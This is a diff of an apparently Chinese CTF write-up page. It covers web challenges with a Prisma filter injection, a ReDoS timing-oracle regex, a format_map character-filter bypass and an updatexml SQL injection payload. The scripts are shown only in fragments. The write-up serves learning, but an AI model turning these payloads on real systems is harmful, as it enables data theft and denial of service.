@@ -19,26 +19,26 @@
 <h2 id="scavenger">Scavenger</h2>
 <p>虽然是签到题，但还是挺麻烦的</p>
 <h3 id="1">1</h3>
-<p><img src="/img/image-20251031150618998.webp" alt="image-20251031150618998"></p>
+<p><img src="/img/image-20251031150618998.webp" alt="image-20251031150618998" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="2">2</h3>
-<p><img src="/img/image-20251031150834426.webp" alt="image-20251031150834426"></p>
+<p><img src="/img/image-20251031150834426.webp" alt="image-20251031150834426" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="5">5</h3>
-<p><img src="/img/image-20251031151422153.webp" alt="image-20251031151422153"></p>
+<p><img src="/img/image-20251031151422153.webp" alt="image-20251031151422153" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="7">7</h3>
-<p><img src="/img/image-20251031151520445.webp" alt="image-20251031151520445"></p>
-<p><img src="/img/image-20251031151541274.webp" alt="image-20251031151541274"></p>
+<p><img src="/img/image-20251031151520445.webp" alt="image-20251031151520445" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
+<p><img src="/img/image-20251031151541274.webp" alt="image-20251031151541274" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="4">4</h3>
-<p><img src="/img/image-20251031151626112.webp" alt="image-20251031151626112"></p>
+<p><img src="/img/image-20251031151626112.webp" alt="image-20251031151626112" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="6">6</h3>
-<p><img src="/img/image-20251031151708987.webp" alt="image-20251031151708987"></p>
+<p><img src="/img/image-20251031151708987.webp" alt="image-20251031151708987" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="3">3</h3>
-<p><img src="/img/image-20251031151746577.webp" alt="image-20251031151746577"></p>
+<p><img src="/img/image-20251031151746577.webp" alt="image-20251031151746577" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h2 id="prismatic-blogs">prismatic blogs</h2>
 <p>首先看到posts的请求设置了published为true</p>
 <p>同时查看seed.js，发现flag确实在published为false的文章里面</p>
 <p>丢给ai
 ai说post那个地方可以用</p>
-<div class="code-block-wrapper" data-lang="SQL" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">SQL</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="sql" data-pagefind-ignore="all"><code><span class="line"><span style="color:#E1E4E8">{</span></span>
+<div class="code-block-wrapper" data-lang="SQL" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">SQL</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="sql" data-pagefind-ignore="all"><code><span class="line"><span style="color:#E1E4E8">{</span></span>
 <span class="line"><span style="color:#F97583">  where</span><span style="color:#E1E4E8">: {</span></span>
 <span class="line"><span style="color:#F97583">    OR</span><span style="color:#E1E4E8">: [</span></span>
 <span class="line"><span style="color:#E1E4E8">      {</span></span>
@@ -51,7 +51,7 @@ ai说post那个地方可以用</p>
 <p>这样的结构绕过published=true</p>
 <p>但实际不行</p>
 <p>调试报错
-<img src="/img/image-20251031193138956.webp" alt="image-20251031193138956"></p>
+<img src="/img/image-20251031193138956.webp" alt="image-20251031193138956" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <p>提示类型不符报错</p>
 <p>由于会被认定为string所以说只能从string的变量入手</p>
 <p>只有tittle body和authorid指向的name和password</p>
@@ -63,7 +63,7 @@ ai说post那个地方可以用</p>
 </blockquote>
 <p>所以无法在published同层使用OR，和他同层的默认是and，所以and or都只能在下一层才有用</p>
 <p>尝试用过lte即&#x3C;=来进行盲注</p>
-<div class="code-block-wrapper" data-lang="PY" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">PY</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="py" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">import</span><span style="color:#E1E4E8"> requests</span></span>
+<div class="code-block-wrapper" data-lang="Python" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">Python</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="py" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">import</span><span style="color:#E1E4E8"> requests</span></span>
 <span class="line"></span>
 <span class="line"><span style="color:#E1E4E8">users </span><span style="color:#F97583">=</span><span style="color:#E1E4E8"> [</span><span style="color:#9ECBFF">"White"</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">"Bob"</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">"Tommy"</span><span style="color:#E1E4E8">, </span><span style="color:#9ECBFF">"Sam"</span><span style="color:#E1E4E8">]</span></span>
 <span class="line"><span style="color:#E1E4E8">up </span><span style="color:#F97583">=</span><span style="color:#E1E4E8"> {}</span></span>
@@ -110,20 +110,20 @@ ai说post那个地方可以用</p>
 <li>如果跟上多个不可能的结尾，那就会造成<code>o(t*m*n)</code>次回溯</li>
 </ol>
 <p>所以构造如下：</p>
-<div class="code-block-wrapper" data-lang="INI" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">INI</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="ini" data-pagefind-ignore="all"><code><span class="line"><span style="color:#E1E4E8">/^(?=uoftctf\{a).*.*.*.*.*.*.*.*.*.*.*.*.*```````$/</span></span></code></pre></div></div>
-<p><img src="/img/image-20251109154655396.webp" alt="image-20251109154655396"></p>
+<div class="code-block-wrapper" data-lang="INI" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">INI</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="ini" data-pagefind-ignore="all"><code><span class="line"><span style="color:#E1E4E8">/^(?=uoftctf\{a).*.*.*.*.*.*.*.*.*.*.*.*.*```````$/</span></span></code></pre></div></div>
+<p><img src="/img/image-20251109154655396.webp" alt="image-20251109154655396" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <p>时间盲注达成，写个脚本跑出来即可</p>
 <h2 id="prepared-1">prepared-1</h2>
 <p>看附件，有密码，登进去没有用</p>
 <p>然后发现原本python f字符串搞定的事他给绕了一大圈，漏洞点应该就在这里</p>
-<p><img src="/img/image-20251109172105953.webp" alt="image-20251109172105953"></p>
+<p><img src="/img/image-20251109172105953.webp" alt="image-20251109172105953" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <p>进去看</p>
-<p><img src="/img/image-20251109193828030.webp" alt="image-20251109193828030"></p>
+<p><img src="/img/image-20251109193828030.webp" alt="image-20251109193828030" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <p>他while循环替换会导致他替换的不只有u和p，用户后续传进来的也会触发</p>
 <p>看wp</p>
 <p>由于<code>.format_map()</code>会对格式化占位符 <code>{}</code> 内的表达式进行“字段查找”</p>
 <p>于是就能够造出下表所示的替换对</p>
-<div class="code-block-wrapper" data-lang="PYTHON" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">PYTHON</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#E1E4E8">replacements </span><span style="color:#F97583">=</span><span style="color:#E1E4E8"> {</span></span>
+<div class="code-block-wrapper" data-lang="Python" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">Python</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#E1E4E8">replacements </span><span style="color:#F97583">=</span><span style="color:#E1E4E8"> {</span></span>
 <span class="line"><span style="color:#9ECBFF">    "'"</span><span style="color:#E1E4E8">: </span><span style="color:#9ECBFF">"</span><span style="color:#79B8FF">{password.__class__.__doc__[11]}</span><span style="color:#9ECBFF">"</span><span style="color:#E1E4E8">,</span></span>
 <span class="line"><span style="color:#9ECBFF">    " "</span><span style="color:#E1E4E8">: </span><span style="color:#9ECBFF">"</span><span style="color:#79B8FF">{password.__class__.__doc__[14]}</span><span style="color:#9ECBFF">"</span><span style="color:#E1E4E8">,</span></span>
 <span class="line"><span style="color:#9ECBFF">    "-"</span><span style="color:#E1E4E8">: </span><span style="color:#9ECBFF">"</span><span style="color:#79B8FF">{password.__class__.__doc__[15]}</span><span style="color:#9ECBFF">"</span><span style="color:#E1E4E8">,</span></span>
@@ -131,10 +131,10 @@ ai说post那个地方可以用</p>
 <span class="line"><span style="color:#9ECBFF">    "("</span><span style="color:#E1E4E8">: </span><span style="color:#9ECBFF">"</span><span style="color:#79B8FF">{password.__class__.__doc__[3]}</span><span style="color:#9ECBFF">"</span><span style="color:#E1E4E8">,</span></span>
 <span class="line"><span style="color:#9ECBFF">    ")"</span><span style="color:#E1E4E8">: </span><span style="color:#9ECBFF">"</span><span style="color:#79B8FF">{password.__class__.__doc__[13]}</span><span style="color:#9ECBFF">"</span></span>
 <span class="line"><span style="color:#E1E4E8">}</span></span></code></pre></div></div>
-<p><img src="/img/image-20251109200151135.webp" alt="image-20251109200151135"></p>
+<p><img src="/img/image-20251109200151135.webp" alt="image-20251109200151135" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <p>用别的obj也能实现类似效果</p>
 <p>这样就饶过字符过滤了，剩下的就是正常的sql inject了</p>
-<div class="code-block-wrapper" data-lang="PYTHON" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">PYTHON</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">import</span><span style="color:#E1E4E8"> requests</span></span>
+<div class="code-block-wrapper" data-lang="Python" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">Python</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">import</span><span style="color:#E1E4E8"> requests</span></span>
 <span class="line"></span>
 <span class="line"><span style="color:#79B8FF">CONDITION_TEMPLATE</span><span style="color:#F97583"> =</span><span style="color:#9ECBFF"> "1' or updatexml(1,concat(0x7e,(select substr(flag,1,30) from flags),0x7e),1) or '1'='1"</span></span>
 <span class="line"></span>
